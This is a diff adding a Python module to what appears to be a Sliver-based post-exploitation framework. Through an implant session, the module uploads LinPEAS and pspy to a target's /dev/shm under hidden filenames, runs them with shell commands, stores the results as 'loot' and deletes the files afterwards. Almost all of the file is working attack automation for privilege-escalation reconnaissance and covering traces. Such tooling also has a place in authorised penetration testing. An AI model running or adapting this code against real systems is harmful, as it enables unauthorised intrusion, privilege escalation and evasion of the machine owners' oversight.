@@ -1,0 +1,197 @@
+"""
+Linux privilege escalation operations: LinPEAS and pspy.
+
+Each public function is a standalone entry point callable from action_runner
+via python_module command type.
+"""
+
+from pathlib import Path
+
+from .base import BaseOperation, save_loot_file, upload_overwrite, execute_long
+from .armory import get_script_path
+
+
+def _is_checked(val) -> bool:
+    """Check if a checkbox form value is truthy."""
+    if isinstance(val, str):
+        return val.lower() not in ("false", "0", "off", "")
+    return bool(val)
+
+
+async def run_linpeas(op_id: str, session_id: str, params: dict):
+    """Upload and execute LinPEAS on the target, capture output, then remove.
+
+    Uses a 20-minute Sliver timeout with an inner ``timeout 1140`` so LinPEAS
+    exits gracefully ~60s before the connection would be killed, preserving
+    any partial output.
+
+    Parameters:
+        filepath: Path to linpeas.sh on the operator machine
+        all_checks: If checked, adds -a (thorough) flag
+        password: If set (and all_checks is on), adds -P <password>
+    """
+    op = BaseOperation(op_id, session_id, action_id=params.get("_action_id"))
+    session = await op.get_session()
+
+    filepath = params.get("filepath", "").strip()
+    all_checks = _is_checked(params.get("all_checks", True))
+    password = params.get("password", "").strip()
+
+    if filepath:
+        local_path = Path(filepath)
+    else:
+        local_path = get_script_path("linpeas")
+
+    if not local_path.exists():
+        op.log(f"LinPEAS not found at {local_path}", level="error")
+        return
+
+    script_data = local_path.read_bytes()
+    op.log(f"Loaded LinPEAS ({len(script_data)} bytes) from {local_path.name}")
+
+    # Upload to a temp location
+    remote_path = "/dev/shm/.linpeas.sh"
+
+    op.log_cmd("upload", local_path.name, dest=remote_path)
+    try:
+        await upload_overwrite(session, remote_path, script_data)
+    except Exception as e:
+        op.log(f"Upload failed: {e}", level="error")
+        return
+
+    # Build arguments: always -q, optionally -a and -P <password>
+    args = ["-q"]
+    if all_checks:
+        args.append("-a")
+        if password:
+            args.extend(["-P", password])
+
+    args_str = " ".join(args)
+
+    # Use timeout 1140 inside the shell so LinPEAS exits gracefully
+    # ~60s before the 1200s Sliver timeout would kill the connection.
+    cmd = f'chmod +x {remote_path} && timeout 1140 {remote_path} {args_str}'
+    op.log(f"[*] execute -- /bin/sh -c {cmd}")
+    try:
+        result = await execute_long(session, "/bin/sh", ["-c", cmd], output=True, timeout=1200)
+        stdout = result.Stdout.decode("utf-8", errors="replace") if result.Stdout else ""
+        stderr = result.Stderr.decode("utf-8", errors="replace") if result.Stderr else ""
+
+        if stdout.strip():
+            local_file = save_loot_file(op.op_id, op.session_id, "linpeas_output.txt", stdout.encode())
+            op.store_loot(
+                "enumeration",
+                "LinPEAS Results",
+                file_path=local_file,
+                description=f"LinPEAS enumeration output ({args_str})",
+                size_bytes=len(stdout),
+            )
+            op.log(f"LinPEAS output collected ({len(stdout)} bytes)")
+        else:
+            op.log("LinPEAS produced no stdout output", level="warn")
+
+        if stderr.strip():
+            op.log(f"LinPEAS stderr (truncated): {stderr[:500]}", level="debug")
+
+    except Exception as e:
+        op.log(f"LinPEAS execution failed: {e}", level="error")
+
+    # Clean up
+    try:
+        op.log(f"[*] rm -- {remote_path}")
+        await session.rm(remote_path)
+    except Exception:
+        op.log(f"Could not clean up {remote_path}", level="debug")
+
+
+async def run_pspy(op_id: str, session_id: str, params: dict):
+    """Upload and execute pspy for process monitoring on the target.
+
+    Runs pspy in two modes (with and without filesystem events) for a
+    configurable duration, then uploads the output.
+
+    Parameters:
+        filepath: Path to pspy binary on the operator machine
+        duration: How long to run each mode in seconds (default: 30)
+    """
+    op = BaseOperation(op_id, session_id, action_id=params.get("_action_id"))
+    session = await op.get_session()
+
+    filepath = params.get("filepath", "").strip()
+    duration = int(params.get("duration", 30))
+
+    if filepath:
+        local_path = Path(filepath)
+    else:
+        local_path = get_script_path("pspy")
+
+    if not local_path.exists():
+        op.log(f"pspy not found at {local_path}", level="error")
+        return
+
+    binary_data = local_path.read_bytes()
+    op.log(f"Loaded pspy ({len(binary_data)} bytes) from {local_path.name}")
+
+    # Upload to /dev/shm
+    remote_path = "/dev/shm/.pspy"
+
+    op.log_cmd("upload", local_path.name, dest=remote_path)
+    try:
+        await upload_overwrite(session, remote_path, binary_data)
+    except Exception as e:
+        op.log(f"Upload failed: {e}", level="error")
+        return
+
+    # Make executable
+    await session.execute("/bin/chmod", ["+x", remote_path], output=True)
+
+    output_parts = []
+
+    # Run pspy -i 1000 for duration seconds (process events only)
+    timeout = duration + 10
+    cmd1 = f'timeout {duration} {remote_path} -i 1000 2>&1 || true'
+    op.log(f"[*] execute -- pspy -i 1000 ({duration}s)")
+    try:
+        result = await execute_long(session, "/bin/sh", ["-c", cmd1], output=True, timeout=timeout)
+        stdout = result.Stdout.decode("utf-8", errors="replace") if result.Stdout else ""
+        if stdout.strip():
+            output_parts.append("=== pspy -i 1000 (process events) ===\n")
+            output_parts.append(stdout)
+            op.log(f"pspy process events collected ({len(stdout)} bytes)")
+    except Exception as e:
+        op.log(f"pspy -i 1000 failed: {e}", level="warn")
+
+    # Run pspy -f -i 1000 for duration seconds (process + filesystem events)
+    cmd2 = f'timeout {duration} {remote_path} -f -i 1000 2>&1 || true'
+    op.log(f"[*] execute -- pspy -f -i 1000 ({duration}s)")
+    try:
+        result = await execute_long(session, "/bin/sh", ["-c", cmd2], output=True, timeout=timeout)
+        stdout = result.Stdout.decode("utf-8", errors="replace") if result.Stdout else ""
+        if stdout.strip():
+            output_parts.append("\n=== pspy -f -i 1000 (process + filesystem events) ===\n")
+            output_parts.append(stdout)
+            op.log(f"pspy filesystem events collected ({len(stdout)} bytes)")
+    except Exception as e:
+        op.log(f"pspy -f -i 1000 failed: {e}", level="warn")
+
+    # Save combined output
+    if output_parts:
+        combined = "".join(output_parts)
+        local_file = save_loot_file(op.op_id, op.session_id, "pspy_output.txt", combined.encode())
+        op.store_loot(
+            "enumeration",
+            "pspy Process Monitor",
+            file_path=local_file,
+            description=f"pspy process monitoring ({duration}s per mode)",
+            size_bytes=len(combined),
+        )
+        op.log(f"pspy output collected ({len(combined)} bytes total)")
+    else:
+        op.log("pspy produced no output", level="warn")
+
+    # Clean up
+    try:
+        op.log(f"[*] rm -- {remote_path}")
+        await session.rm(remote_path)
+    except Exception:
+        op.log(f"Could not clean up {remote_path}", level="debug")
